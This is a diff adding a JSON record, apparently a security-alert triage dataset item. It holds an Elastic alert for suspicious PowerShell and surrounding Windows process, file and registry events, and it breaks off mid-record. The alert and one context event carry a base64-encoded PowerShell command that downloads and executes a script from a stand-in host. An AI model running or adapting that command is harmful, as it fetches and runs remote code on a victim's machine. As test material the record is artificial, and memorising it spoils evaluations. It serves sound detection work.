@@ -1,0 +1,1347 @@
+{
+  "example_id": "06f0d29dc89bab415a0647adbe78a9124a4876a35ec247477d2c3eb7ed770003",
+  "inputs": {
+    "alert": {
+      "event.action": "created-process",
+      "event.category": [
+        "process"
+      ],
+      "event.code": "4688",
+      "event.type": [
+        "start"
+      ],
+      "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+      "kibana.alert.original_time": "2026-12-11T19:07:13.230Z",
+      "kibana.alert.reason": "process event with process powershell.exe, parent process cmd.exe, by dmorgan on 40e192a9-6afd-411c-9b35-a2071a159fbf created medium alert Suspicious Windows Powershell Arguments.",
+      "kibana.alert.risk_score": 47,
+      "kibana.alert.rule.description": "Identifies the execution of PowerShell with suspicious argument values. This behavior is often observed during malware installation leveraging PowerShell.",
+      "kibana.alert.rule.name": "Suspicious Windows Powershell Arguments",
+      "kibana.alert.rule.threat": [
+        {
+          "framework": "MITRE ATT&CK",
+          "technique": [
+            {
+              "reference": "https://attack.mitre.org/techniques/T1059/",
+              "name": "Command and Scripting Interpreter",
+              "subtechnique": [
+                {
+                  "reference": "https://attack.mitre.org/techniques/T1059/001/",
+                  "name": "PowerShell",
+                  "id": "T1059.001"
+                }
+              ],
+              "id": "T1059"
+            }
+          ],
+          "tactic": {
+            "reference": "https://attack.mitre.org/tactics/TA0002/",
+            "name": "Execution",
+            "id": "TA0002"
+          }
+        },
+        {
+          "framework": "MITRE ATT&CK",
+          "technique": [
+            {
+              "reference": "https://attack.mitre.org/techniques/T1105/",
+              "name": "Ingress Tool Transfer",
+              "id": "T1105"
+            }
+          ],
+          "tactic": {
+            "reference": "https://attack.mitre.org/tactics/TA0011/",
+            "name": "Command and Control",
+            "id": "TA0011"
+          }
+        },
+        {
+          "framework": "MITRE ATT&CK",
+          "technique": [
+            {
+              "reference": "https://attack.mitre.org/techniques/T1027/",
+              "name": "Obfuscated Files or Information",
+              "subtechnique": [
+                {
+                  "reference": "https://attack.mitre.org/techniques/T1027/010/",
+                  "name": "Command Obfuscation",
+                  "id": "T1027.010"
+                }
+              ],
+              "id": "T1027"
+            },
+            {
+              "reference": "https://attack.mitre.org/techniques/T1140/",
+              "name": "Deobfuscate/Decode Files or Information",
+              "id": "T1140"
+            }
+          ],
+          "tactic": {
+            "reference": "https://attack.mitre.org/tactics/TA0005/",
+            "name": "Stealth",
+            "id": "TA0005"
+          }
+        }
+      ],
+      "kibana.alert.severity": "medium",
+      "process.command_line": "powershell.exe  -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+      "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "process.name": "powershell.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.parent.name": "cmd.exe",
+      "process.pid": 8156,
+      "user.domain": "40E192A9-6AFD-4",
+      "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+      "user.name": "dmorgan",
+      "winlog.channel": "Security",
+      "winlog.event_id": "4688"
+    },
+    "triggering_events": [
+      {
+        "@timestamp": "2026-12-11T19:07:13.230Z",
+        "event.action": "created-process",
+        "event.category": [
+          "process"
+        ],
+        "event.code": "4688",
+        "event.type": [
+          "start"
+        ],
+        "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+        "process.command_line": "powershell.exe  -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+        "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "process.name": "powershell.exe",
+        "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+        "process.parent.name": "cmd.exe",
+        "process.pid": 8156,
+        "user.domain": "40E192A9-6AFD-4",
+        "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+        "user.name": "dmorgan",
+        "winlog.channel": "Security",
+        "winlog.event_id": "4688"
+      }
+    ],
+    "context": {
+      "window_minutes": 5,
+      "event_codes": [
+        "1",
+        "3",
+        "8",
+        "11",
+        "12",
+        "13",
+        "14",
+        "22",
+        "4688",
+        "4698",
+        "4702",
+        "4104"
+      ],
+      "events": [
+        {
+          "@timestamp": "2026-12-11T19:02:25.147Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\system32\\svchost.exe -k GPSvcGroup",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\services.exe",
+          "process.parent.name": "services.exe",
+          "process.pid": 3376,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:03:09.219Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\system32\\appidcertstorecheck.exe\"",
+          "process.executable": "C:\\Windows\\System32\\appidcertstorecheck.exe",
+          "process.name": "appidcertstorecheck.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 5044,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:03:09.230Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\appidcertstorecheck.exe",
+          "process.parent.name": "appidcertstorecheck.exe",
+          "process.pid": 3260,
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-19",
+          "user.name": "LOCAL SERVICE",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:03:53.728Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\system32\\vssvc.exe",
+          "process.executable": "C:\\Windows\\System32\\VSSVC.exe",
+          "process.name": "VSSVC.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\services.exe",
+          "process.parent.name": "services.exe",
+          "process.pid": 6520,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:03:53.774Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\System32\\svchost.exe -k swprv",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\services.exe",
+          "process.parent.name": "services.exe",
+          "process.pid": 2292,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:03:54.679Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\System32\\winevt\\Logs\\Microsoft-Windows-Storsvc%4Diagnostic.evtx",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1300-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1348,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "LOCAL SERVICE",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.471Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\System32\\sdbinst.exe -m -bg",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.parent.command_line": "C:\\Windows\\System32\\svchost.exe -k LocalSystemNetworkRestricted -p",
+          "process.parent.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1546.011,technique_name=Application Shimming",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.471Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\System32\\sdbinst.exe -m -bg",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 3528,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.562Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.parent.name": "sdbinst.exe",
+          "process.pid": 3044,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.645Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\apppatch\\MergeSdbFiles",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.649Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\apppatch\\MergeSdbFiles\\01DA54B25CE0D000.msimain.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.653Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "registry.data.strings": [
+            "Microsoft System Installer Compatibility Database"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\SdbUpdates\\msimain.sdb\\01DA54B25CE0D000.msimain.sdb\\FriendlyName",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.655Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\apppatch\\MergeSdbFiles\\01DA54B25CE0D000.sysmain.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.657Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "registry.data.strings": [
+            "Microsoft Windows Application Compatibility Fix Database"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\SdbUpdates\\sysmain.sdb\\01DA54B25CE0D000.sysmain.sdb\\FriendlyName",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:04.665Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\temp.01DD89A26403ABA5.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:08.863Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\temp.01DD89A26403FA07.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:10.947Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\temp.01DD89A267C25668.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:11.345Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\SystemTemp\\temp.01DD89A267C295FE.sdb",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-4924-6B1C-8801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\sdbinst.exe",
+          "process.name": "sdbinst.exe",
+          "process.pid": 3528,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:44.299Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "taskhostw.exe",
+          "process.executable": "C:\\Windows\\System32\\taskhostw.exe",
+          "process.name": "taskhostw.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 3880,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:44.350Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "registry.data.strings": [
+            "3"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\Microsoft\\Windows\\Flighting\\FeatureConfig\\BootstrapUsageDataReporting\\Index",
+          "rule.name": "technique_id=T1053,technique_name=Scheduled Task/Job",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:04:44.360Z",
+          "event.action": "scheduled-task-updated",
+          "event.category": [
+            "iam",
+            "configuration"
+          ],
+          "event.code": "4702",
+          "event.type": [
+            "change",
+            "admin"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4702"
+        },
+        {
+          "@timestamp": "2026-12-11T19:05:54.477Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\Temp\\pool_tags_summary.json.dup",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3B09-6B1C-B500-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 3356,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:05:54.477Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\Temp\\pool_tags_summary.json",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3B09-6B1C-B500-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 3356,
+          "rule.name": "technique_id=T1574.010,technique_name=Services File Permissions Weakness",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.071Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "C:\\Windows\\System32\\smartscreen.exe -Embedding",
+          "process.executable": "C:\\Windows\\System32\\smartscreen.exe",
+          "process.name": "smartscreen.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 1772,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.134Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3E0C-6B1C-3801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 7476,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\cmd.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.135Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\"C:\\Windows\\System32\\cmd.exe\" /c powershell.exe -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.parent.name": "powershell.exe",
+          "process.pid": 5284,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.150Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "\\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+          "process.executable": "C:\\Windows\\System32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 2092,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.150Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8C01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.pid": 5284,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.229Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8C01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.pid": 5284,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
